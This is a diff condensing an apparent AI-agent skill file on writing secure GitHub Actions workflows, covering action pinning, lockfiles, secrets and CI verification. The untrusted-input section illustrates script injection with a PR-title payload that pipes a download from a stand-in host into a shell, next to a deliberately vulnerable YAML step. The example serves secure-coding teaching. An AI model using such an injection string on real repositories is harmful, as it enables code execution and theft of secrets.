@@ -13,10 +13,9 @@ metadata:
 <!-- Generated from .claude/skills/github-actions/SKILL.md by scripts/sync_hermes_skills.py. Edit the source and re-run the script. -->
 # GitHub Actions
 
-A workflow file is shared infrastructure. It runs on every contributor's push,
-holds the repository's token and secrets, and blocks every merge when it is
-wrong. So: read the repo first, start small, harden what gets written, prove it
-runs, and ship it through a pull request people can review.
+A workflow runs on every contributor's push, holds the repository's token and
+secrets, and blocks every merge when it is wrong. Read the repo first, start
+small, harden, prove it runs, and ship it through a pull request.
 
 ## When to Use
 
@@ -26,28 +25,26 @@ Use when the user invokes /github-actions, asks to add or set up CI/CD, a pipeli
 
 ```bash
 ls .github/workflows/ .github/actions/ .github/dependabot.yml 2>/dev/null
-gh api repos/{owner}/{repo} --jq .default_branch   # gh fills {owner}/{repo}
-gh pr checks <recent-pr-number> --required         # what gates merging today
+gh api 'repos/{owner}/{repo}' --jq .default_branch   # gh fills {owner}/{repo}
+gh pr checks RECENT_PR_NUMBER --required             # what gates merging today
 ```
 
-- **Existing workflows are the convention.** Match their naming, runner,
-  pinning and caching. Add a job to an existing workflow before creating a file
-  that repeats checkout and install.
-- **Find the commands people really run** (`package.json` scripts, Makefile,
-  tox/nox, CONTRIBUTING), run them locally, and have CI call those same entry
-  points. A private test invocation in CI drifts from what people run.
-- **Take tool versions from the repo's own files** (`.nvmrc`,
-  `.python-version`, `go.mod`) through the setup action's `*-version-file`
-  input. Quote a version written inline: unquoted `3.10` is the number 3.1.
+- **Follow the existing workflows**: naming, runner, pinning, caching. Add a
+  job to an existing workflow before creating a file that repeats its setup.
+- **Call the commands people run** (`package.json` scripts, Makefile, tox,
+  CONTRIBUTING), after running them locally.
+- **Take tool versions from the repo's files** (`.nvmrc`, `.python-version`,
+  `go.mod`) through the setup action's `*-version-file` input. Quote a version
+  written inline: unquoted `3.10` is the number 3.1.
 - **Know what gates merging.** Required checks match on job name. A renamed
   job, or a required workflow skipped by a `paths:` or `branches:` filter,
-  leaves every PR waiting on a check that never reports. With a merge queue,
-  required workflows also need the `merge_group` trigger.
+  leaves every PR waiting forever. With a merge queue, required workflows also
+  need the `merge_group` trigger.
 
 ## Start with the smallest useful workflow
 
-One job running checks that already pass locally, on pull requests and the
-default branch. A matrix, coverage, deploys and bots come later, one PR each.
+One job with checks that already pass locally. A matrix, coverage, deploys and
+bots come later, one PR each.
 
 ```yaml
 name: CI
@@ -81,132 +78,123 @@ jobs:
       - run: npm test
 ```
 
-- **Triggers**: `pull_request` plus `push` to the default branch only; a bare
-  `on: push` runs twice for every PR branch. `workflow_dispatch` (manual) and
-  `schedule` (cron, in UTC) work only once the file is on the default branch.
-- **`permissions`**: naming one permission sets all others to none, so the
-  top-level `contents: read` is the whole grant. A job that needs more
-  (`contents: write` for a release, `pull-requests: write` to comment) gets its
-  own block, which replaces the top-level one: repeat `contents: read`.
-- **`persist-credentials: false`**: checkout otherwise leaves the token in the
-  git config for every later step. Drop it only in a job that pushes.
-- **`concurrency`**: cancels a PR's superseded runs and lets default-branch
-  runs finish. Never cancel a deploy or release halfway.
-- **`timeout-minutes`**: the default is 360, so one hung test burns six hours.
-  Set two to three times the normal duration.
-- **`cache:`** on the setup action handles dependency caching. **No matrix**
-  until the project claims support for several versions or systems.
+- **Triggers**: a bare `on: push` runs twice for every PR branch.
+  `workflow_dispatch` and `schedule` (cron, UTC) work only once the file is on
+  the default branch.
+- **`permissions`**: naming one permission sets all others to none. A job-level
+  block replaces the top-level one, so repeat `contents: read` in it.
+- **`persist-credentials: false`**: drop it only in a job that pushes.
+- **`concurrency`**: cancel superseded PR runs. Never cancel a deploy or
+  release halfway.
+- **`timeout-minutes`**: the default is 360. Set two to three times the normal
+  duration.
+- **Runner**: `ubuntu-latest` moves to a new Ubuntu release when GitHub decides.
+  Name a version (`ubuntu-24.04`) when the job depends on system packages.
 
-## Pin actions to a commit SHA
+## Lock what the workflow runs
 
-A tag can be repointed: whoever controls an action's repository, or breaks into
-it, can move `v4` to new code that runs with the workflow's token and secrets.
-A full commit SHA cannot move. Pin every action and reusable workflow from
-another repository, `actions/*` included; one rule is easier to audit than two.
+A tag can be repointed to new code that runs with the workflow's token and
+secrets. GitHub offers two protections:
 
-Version numbers from memory are stale. Look them up each time:
+**The repo has `.github/workflows/actions.lock`.** The lockfile records a commit
+for every action, including the actions those actions use, which SHA pins do not
+cover. Keep `uses:` on version tags, run `gh actions-lock` after every change to
+a `uses:` line, and commit the result. Never edit the file by hand, and never
+pass `--accept-moved` without the user's yes: it accepts rewritten history.
+
+**No lockfile.** Pin every action from another repository to a full commit SHA,
+`actions/*` included. Look versions up; those from memory are stale:
 
 ```bash
 gh api repos/OWNER/REPO/releases/latest --jq .tag_name   # e.g. v1.2.3
 git ls-remote https://github.com/OWNER/REPO 'refs/tags/v1.2.3' 'refs/tags/v1.2.3^{}'
 ```
 
-If a second line ending in `^{}` is printed, the tag is annotated and that line
-holds the commit: use it, not the tag object above it. Without `gh`, list tags
-with `git ls-remote --sort=-v:refname --tags <url> 'v*' | head`. Resolve
-against the action's own repository, never a fork.
+If a second line ending in `^{}` is printed, that line holds the commit. Resolve
+against the action's own repository, never a fork. Write `uses:
+OWNER/REPO@<sha> # v1.2.3`; with the version on the same line, Dependabot updates
+both. SHA pins get no Dependabot security alerts, so add a `package-ecosystem:
+github-actions` entry to `.github/dependabot.yml` if it is missing.
 
-Write `uses: OWNER/REPO@<sha> # v1.2.3`. With the version on the same line,
-Dependabot updates SHA and comment together. A pin never updates itself and
-gets no Dependabot security alerts, so `.github/dependabot.yml` needs a
-`package-ecosystem: github-actions` entry; add one if it is missing.
+GitHub recommends the lockfile over SHA pins. Propose it when a repo has many
+third-party actions, but let the owner decide. Setup is `gh extension install
+github/gh-actions-lock`, then `gh actions-lock`. An allowlist of tag-pinned
+actions stops matching afterwards, because it is checked against the locked SHAs.
 
-Exception: a repo with `.github/workflows/actions.lock` uses GitHub's workflow
-dependency lockfile. Keep `uses:` on version tags there, run `gh actions-lock`
-after changing any, and never edit the lockfile by hand. Adopting a lockfile is
-the owner's call: propose it, don't introduce it.
+**Reusable workflows** (`jobs.<id>.uses`) from another repository are not covered
+by the lockfile. Pin them to a full SHA in either case.
 
 ## Untrusted input and secrets
 
-`${{ }}` expressions are pasted into a `run:` script as text before the shell
-starts, so a pull request titled `"; curl evil.example | sh; "` becomes code.
-Anything an outsider can type is untrusted: PR and issue titles and bodies,
-comments, labels, branch names (`github.head_ref`), commit messages, author
-names. Pass those to the script as data:
+`${{ }}` is pasted into a `run:` script before the shell starts, so a PR titled
+`"; curl evil.example | sh; "` becomes code. Anything an outsider can type is
+untrusted: titles, bodies, comments, labels, branch names (`github.head_ref`),
+commit messages, author names. Pass it as data:
 
 ```yaml
-# vulnerable: the title becomes part of the script
+# vulnerable
 - run: echo "Checking ${{ github.event.pull_request.title }}"
 
-# safe: the title arrives in a variable the shell never parses as code
+# safe
 - env:
     TITLE: ${{ github.event.pull_request.title }}
   run: echo "Checking $TITLE"
 ```
 
-Secrets go into the `env:` of the one step that uses them; set job-wide, every
-step and action in the job can read them. Keep them out of the log (no `echo`,
-`set -x` or `env` dump): masking matches the exact value only, so a base64 or
-JSON-wrapped copy prints in clear. Prefer OIDC (`id-token: write`) to a stored
-key. Name the secrets the workflow expects in the PR; only the owner can add
-them.
-
-Under `pull_request`, a PR from a fork gets a read-only token and no secrets.
-That is the protection working, so skip the secret-dependent steps for forks.
-`pull_request_target`, `workflow_run` and `issue_comment` do run with the base
-repository's secrets and a write token, on events an outsider can cause. Never
-run fork code where those are in reach, and read
-`references/privileged-triggers.md` before using any of the three.
+- Put secrets in the `env:` of the one step that uses them. Never `echo` them or
+  dump `env`: masking matches the exact value only, so a base64 copy prints in
+  clear.
+- Prefer OIDC (`id-token: write`) to a stored cloud key.
+- Name the secrets the workflow expects in the PR. Only the owner can add them.
+- Fork PRs under `pull_request` get a read-only token and no secrets. Skip the
+  secret-dependent steps for them.
+- `pull_request_target`, `workflow_run` and `issue_comment` run with secrets on
+  events an outsider can cause. Read
+  [references/privileged-triggers.md](references/privileged-triggers.md) before
+  using any of them.
 
 ## Validate before pushing
 
-A broken workflow fails only after the push, in front of everyone. Run
-`actionlint` from the repo root: it checks syntax, expressions, action inputs
-and, with `shellcheck` installed, the `run:` scripts. Install it with `go
-install github.com/rhysd/actionlint/cmd/actionlint@latest`,
-`brew install actionlint`, or the download script in its README.
+Run `actionlint` from the repo root (`go install
+github.com/rhysd/actionlint/cmd/actionlint@latest` or `brew install
+actionlint`). With `shellcheck` installed it also checks the `run:` scripts.
 
-Without it, at least prove the file parses (`yq . FILE`, or `python3 -c 'import
-sys,yaml; yaml.safe_load(open(sys.argv[1]))' FILE`) and say in the PR that
-actionlint was not run. PyYAML loads the `on:` key as boolean `True`; that is a
-YAML 1.1 quirk, not a defect.
+Without it, at least prove that the file parses (`yq . FILE`) and say in the PR
+that actionlint was not run. PyYAML loads the `on:` key as boolean `True`; that
+is not a defect.
 
 ## Verify after pushing
 
 The work is done when a run has passed, not when the file is committed.
 
 ```bash
-git push -u origin <branch>
-gh run list --branch <branch> --limit 5         # run id; appears after a few seconds
-gh run watch <run-id> --exit-status --compact   # blocks; non-zero on failure
-gh run view <run-id> --log-failed > /tmp/ci.log 2>&1
-grep -n -i -m 20 'error\|fail' /tmp/ci.log      # grep the log, don't dump it
+git push -u origin BRANCH
+gh run list --branch BRANCH --limit 5         # run id; appears after a few seconds
+gh run watch RUN_ID --exit-status --compact   # blocks; non-zero on failure
+gh run view RUN_ID --log-failed > /tmp/ci.log 2>&1
+grep -n -i -m 20 'error\|fail' /tmp/ci.log
 ```
 
 On failure, read the failing step's log, reproduce locally, fix the cause and
-push again. Read `references/troubleshooting.md` when no run appears, the
-failure does not reproduce locally, the push is rejected, or the run is slow.
+push again. Read [references/troubleshooting.md](references/troubleshooting.md)
+when no run appears, the failure does not reproduce locally, the push is
+rejected, or the run is slow.
 
-Green has to mean the checks passed. Do not get there with `continue-on-error`,
-`|| true`, `if: false`, a deleted or skipped test, loosened lint rules, or a
-filter that keeps the failing job from running. If a check already fails on the
-default branch, or is flaky (confirm with one
-`gh run rerun <run-id> --failed`), say so and let the user decide.
+Never reach green with `continue-on-error`, `|| true`, `if: false`, a deleted or
+skipped test, loosened lint rules, or a filter that keeps the job from running.
+If a check already fails on the default branch or is flaky (confirm with one
+`gh run rerun RUN_ID --failed`), say so and let the user decide.
 
 ## Ship it through a draft PR
 
-A workflow changes how everyone on the repo works: new waits, new ways to fail,
-new spend. Open a draft PR instead of pushing to the default branch; it is also
-where a `pull_request` workflow first proves itself. Write the description with
-`github-docs` so a reviewer learns, without reading YAML: what triggers the
-workflow and what it now blocks; the permissions, secrets and actions it brings
-in; what the owner must set up by hand (secrets, required checks,
-environments); how to run the same checks locally; and a link to a passing run.
+Write the description with `github-docs`. It must say what triggers the workflow
+and what it now blocks; which permissions, secrets and actions it brings in;
+what the owner has to set up by hand; how to run the same checks locally; and
+link a passing run.
 
 ## Related skills
 
-- `github-releases`: versioning, tagging and publishing. Its reference file has
-  a tag-triggered release workflow to build on.
-- `github-docs`: the PR description and README, scaled to blast radius.
-- `github-lookup`: search for an existing action or starter workflow first.
-- `lean-output`: CI logs are long. Send them to a file and grep them.
+- `github-releases`: versioning, tagging and a tag-triggered release workflow.
+- `github-docs`: the PR description and README.
+- `github-lookup`: search for an existing action first.
+- `lean-output`: send CI logs to a file and grep them.
